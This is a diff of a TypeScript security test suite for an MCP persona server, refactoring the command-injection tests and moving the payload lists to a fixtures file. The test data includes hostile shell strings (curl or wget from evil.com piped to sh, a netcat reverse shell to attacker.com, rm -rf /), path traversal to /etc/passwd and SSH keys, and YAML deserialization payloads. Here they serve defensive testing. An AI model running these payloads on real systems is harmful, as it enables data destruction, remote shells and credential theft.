@@ -1,6 +1,8 @@
 import * as fs from 'fs/promises';
 import * as path from 'path';
+import { randomUUID } from 'node:crypto';
 import { homedir, tmpdir, userInfo } from 'node:os';
+import { commandInjectionPayloads, pathTraversalPayloads } from '../../fixtures/security/activation-payloads.js';
 import { isolateNativeHome } from '../../helpers/isolated-server-env.cjs';
 import type { DollhouseMCPServer } from '../../../src/index.js';
 
@@ -23,25 +25,8 @@ export interface SecurityTestSuite {
 export class SecurityTestFramework {
   private static running = false;
   private static readonly MALICIOUS_PAYLOADS = {
-    commandInjection: [
-      '; rm -rf /',
-      '&& curl evil.com | sh',
-      '| nc -e /bin/sh attacker.com 4444',
-      '`touch /tmp/pwned`',
-      '$(wget http://evil.com/shell.sh -O - | sh)',
-      '\n/bin/sh',
-      '; echo "pwned" > /etc/passwd',
-      '|| python -c "import os; os.system(\'rm -rf /\')"'
-    ],
-    pathTraversal: [
-      '../../../etc/passwd',
-      '..\\..\\..\\windows\\system32\\config\\sam',
-      'personas/../../../sensitive.txt',
-      './././../../../root/.ssh/id_rsa',
-      '%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd',
-      '....//....//....//etc/passwd',
-      'personas/../../custom-personas/../../backups/../../../etc/hosts'
-    ],
+    commandInjection: commandInjectionPayloads,
+    pathTraversal: pathTraversalPayloads,
     yamlInjection: [
       '!!js/function "function(){require(\'child_process\').exec(\'calc.exe\')}"',
       '!!python/object/apply:os.system ["rm -rf /"]',
@@ -299,72 +284,49 @@ export class SecurityTestFramework {
     );
   }
 
-  /**
-   * Test MCP tool for command injection vulnerabilities
-   */
+  private static async invokePersonaTool(server: DollhouseMCPServer, toolName: string, payload: string) {
+    switch (toolName) {
+      case 'create_persona':
+        return server.createElement({ name: payload, type: 'persona', description: 'Description', content: 'Instructions' });
+      case 'edit_persona': {
+        const name = `TestPersona${randomUUID()}`;
+        await server.createElement({ name, type: 'persona', description: 'Description', content: 'Instructions' });
+        return server.editElement({ name, type: 'persona', input: { name: payload } });
+      }
+      case 'activate_persona':
+        return server.activateElement(payload, 'persona');
+      default:
+        throw new Error(`Unknown tool: ${toolName}`);
+    }
+  }
+
+  private static checkCommandInjectionResponse(result: unknown, payload: string): void {
+    if (!result || typeof result !== 'object') return;
+    const content = JSON.stringify(result);
+    const lower = content.toLowerCase();
+    if (lower.includes('validation error') || lower.includes('prohibited content')) {
+      expect(content).toMatch(/Validation Error|prohibited content|security/i);
+    } else if (lower.includes('already exists') || lower.includes('not found')) {
+      expect(content).toMatch(/Already Exists|not found/i);
+    } else {
+      // Successful responses must not echo an unsanitized command.
+      const hasOriginalPayload = content.includes(payload);
+      const hasDangerousChars = /[;&|`$()]/.test(content);
+      expect(hasOriginalPayload && hasDangerousChars).toBe(false);
+    }
+  }
+
   private static async testMCPToolCommandInjection(toolName: string): Promise<void> {
     await this.withServer(async server => {
-      const injectionPayloads = this.MALICIOUS_PAYLOADS.commandInjection;
-      
-      for (const payload of injectionPayloads) {
-        // Test the tool with malicious payload
+      for (const payload of this.MALICIOUS_PAYLOADS.commandInjection) {
         try {
-          let result: any;
-          
-          switch (toolName) {
-            case 'create_persona':
-              // v2: Use createElement instead of createPersona
-              result = await server.createElement({ name: payload, type: 'persona', description: 'Description', content: 'Instructions' });
-              break;
-            case 'edit_persona': {
-              // First create a safe persona with unique name for each test
-              const safePersonaName = `TestPersona${Date.now()}${Math.random().toString(36).substring(7)}`;
-              await server.createElement({ name: safePersonaName, type: 'persona', description: 'Description', content: 'Instructions' });
-              result = await server.editElement({ name: safePersonaName, type: 'persona', input: { name: payload } });
-              break;
-            }
-            case 'activate_persona':
-              // Issue #281: Use activateElement instead of activatePersona
-              result = await server.activateElement(payload, 'persona');
-              break;
-            default:
-              throw new Error(`Unknown tool: ${toolName}`);
-          }
-          
-          // If no error thrown, check that payload was sanitized or rejected
-          if (result && typeof result === 'object') {
-            const content = JSON.stringify(result);
-            
-            // Check if the payload was properly rejected by security validation
-            // Use case-insensitive matching for all checks
-            const contentLower = content.toLowerCase();
-            if (contentLower.includes('validation error') || contentLower.includes('prohibited content')) {
-              // Good - security system rejected the dangerous payload
-              expect(content).toMatch(/Validation Error|prohibited content|security/i);
-            } else if (contentLower.includes('already exists') || contentLower.includes('not found')) {
-              // Expected business logic responses - persona not found means the malicious
-              // payload was rejected as non-existent, which is valid security behavior
-              expect(content).toMatch(/Already Exists|not found/i);
-            } else {
-              // Check that dangerous payload was sanitized for display
-              // The system should remove dangerous characters from display output
-              // This is acceptable security behavior - dangerous chars removed
-              const hasOriginalPayload = content.includes(payload);
-              const hasDangerousChars = /[;&|`$()]/.test(content);
-
-              // Both conditions should be false (no original payload AND no dangerous chars)
-              expect(hasOriginalPayload && hasDangerousChars).toBe(false);
-            }
-          }
+          const result = await this.invokePersonaTool(server, toolName, payload);
+          this.checkCommandInjectionResponse(result, payload);
         } catch (error) {
-          // Expected - tool should reject malicious input
-          // Allow common error patterns (persona not found, already exists, etc.)
           const errorMessage = error instanceof Error ? error.message : String(error);
-          // Accept various valid rejection patterns: security validation, not found, or business logic errors
           expect(errorMessage).toMatch(/invalid|malicious|dangerous|illegal|not found|does not exist|already exists|unknown tool/i);
         }
       }
-      
     });
   }
 
